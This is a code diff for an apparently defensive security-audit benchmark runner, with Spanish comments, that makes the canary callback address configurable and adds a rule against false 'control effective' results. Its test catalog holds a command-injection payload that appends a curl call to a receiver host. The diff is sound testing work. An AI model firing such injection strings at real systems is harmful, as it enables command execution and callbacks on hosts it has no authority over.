@@ -17,6 +17,7 @@
 
 from __future__ import annotations
 
+import os
 import uuid
 from typing import Any, Dict, List, Optional
 
@@ -32,6 +33,12 @@ from .schema import (
 
 # Token placeholder que se sustituye por un canario único en tiempo de ejecución
 CANARY_PLACEHOLDER = "{canary_token}"
+
+# Placeholder para la dirección del receptor ALCANZABLE DESDE LA VÍCTIMA.
+# NO debe hardcodearse a 127.0.0.1: dentro del contenedor víctima esa IP apunta
+# al propio contenedor, no al receptor. En Docker Compose usar el nombre de
+# servicio (p.ej. http://receiver:8888) vía QA_RECEIVER_CALLBACK_URL.
+CALLBACK_PLACEHOLDER = "{receiver_callback}"
 
 DEFAULT_BASE_URL = "http://localhost:8080"
 DEFAULT_RECEIVER_URL = "http://127.0.0.1:8888"
@@ -158,7 +165,7 @@ def _default_catalog() -> List[Dict[str, Any]]:
                     "description": "Inyección de comando con callback canario",
                     "method": "POST",
                     "requires_canary": True,
-                    "params": {"host": "127.0.0.1; curl http://127.0.0.1:8888/log?t={canary_token}"},
+                    "params": {"host": "127.0.0.1; curl {receiver_callback}/log?t={canary_token}"},
                 }
             ],
         },
@@ -191,9 +198,22 @@ class BenchmarkRunner:
         base_url: str = DEFAULT_BASE_URL,
         receiver_url: str = DEFAULT_RECEIVER_URL,
         catalog: Optional[List[Dict[str, Any]]] = None,
+        receiver_callback_url: Optional[str] = None,
     ):
         self.base_url = base_url.rstrip("/")
+        # URL del receptor tal como la ve ESTE proceso (para leer /log, evaluar).
         self.receiver_url = receiver_url.rstrip("/")
+        # URL del receptor ALCANZABLE DESDE LA VÍCTIMA (lo que se inyecta en el
+        # payload de callback). Orden de prioridad:
+        #   1) argumento explícito
+        #   2) variable de entorno QA_RECEIVER_CALLBACK_URL (ideal en Docker)
+        #   3) receiver_url (válido solo cuando víctima y auditor comparten host)
+        callback = (
+            receiver_callback_url
+            or os.environ.get("QA_RECEIVER_CALLBACK_URL")
+            or self.receiver_url
+        )
+        self.receiver_callback_url = callback.rstrip("/")
         raw = catalog if catalog is not None else _default_catalog()
         self.cases: List[TestCaseDef] = [TestCaseDef.from_dict(c) for c in raw]
 
@@ -218,9 +238,16 @@ class BenchmarkRunner:
     # Sustitución recursiva de tokens canarios
     # ------------------------------------------------------------------ #
     def _replace_canary_recursive(self, data: Any, token: str) -> Any:
-        """Reemplaza CANARY_PLACEHOLDER por `token` en toda la estructura."""
+        """Reemplaza los placeholders en toda la estructura de forma recursiva.
+
+        Sustituye tanto ``CANARY_PLACEHOLDER`` (por el token canario único) como
+        ``CALLBACK_PLACEHOLDER`` (por la dirección del receptor alcanzable desde
+        la víctima). Así el payload L4 nunca queda clavado a 127.0.0.1.
+        """
         if isinstance(data, str):
-            return data.replace(CANARY_PLACEHOLDER, token)
+            return data.replace(CANARY_PLACEHOLDER, token).replace(
+                CALLBACK_PLACEHOLDER, self.receiver_callback_url
+            )
         if isinstance(data, dict):
             return {k: self._replace_canary_recursive(v, token) for k, v in data.items()}
         if isinstance(data, list):
@@ -237,6 +264,23 @@ class BenchmarkRunner:
         return "audit_" + uuid.uuid4().hex[:12]
 
     # ------------------------------------------------------------------ #
+    # Decisión de estado (regla única, testeable)
+    # ------------------------------------------------------------------ #
+    @staticmethod
+    def _decide_status(defect_found: bool, probe_error: bool) -> str:
+        """Determina el estado del caso según la regla anti-falsos-positivos.
+
+        - Defecto confirmado           -> CONTROL_FALLIDO
+        - Sin defecto pero con error   -> ERROR  (no "efectivo")
+        - Sin defecto y sin error      -> CONTROL_EFECTIVO
+        """
+        if defect_found:
+            return STATUS_CONTROL_FALLIDO
+        if probe_error:
+            return STATUS_ERROR
+        return STATUS_CONTROL_EFECTIVO
+
+    # ------------------------------------------------------------------ #
     # Ejecución de un único caso (esqueleto)
     # ------------------------------------------------------------------ #
     def _run_case(self, case: TestCaseDef) -> TestCaseResult:
@@ -245,6 +289,23 @@ class BenchmarkRunner:
         Este esqueleto realiza las peticiones HTTP sólo cuando un servidor está
         disponible; cualquier fallo de red se traduce en estado ERROR en lugar
         de propagar la excepción.
+
+        REGLA DE ESTADO (de obligado cumplimiento al implementar la lógica en
+        vivo, para no reportar falsos "todo en orden"):
+
+          1. Si CUALQUIER sonda detecta un defecto confirmado
+             -> CONTROL_FALLIDO.
+          2. En caso contrario, si CUALQUIER sonda terminó en error de red /
+             excepción (sin un veredicto válido) -> ERROR.
+             NUNCA marcar CONTROL_EFECTIVO cuando hubo errores parciales: un
+             control sólo es "efectivo" si TODAS sus sondas se ejecutaron sin
+             error y ninguna detectó defecto.
+          3. Sólo si TODAS las sondas se ejecutaron correctamente y ninguna
+             detectó defecto -> CONTROL_EFECTIVO.
+
+        Para L4 (callback de red) el defecto se confirma consultando el receptor
+        en self.receiver_url; el payload usa self.receiver_callback_url como
+        destino alcanzable desde la víctima.
         """
         try:
             # La lógica HTTP real (peticiones a self.base_url + evaluación del
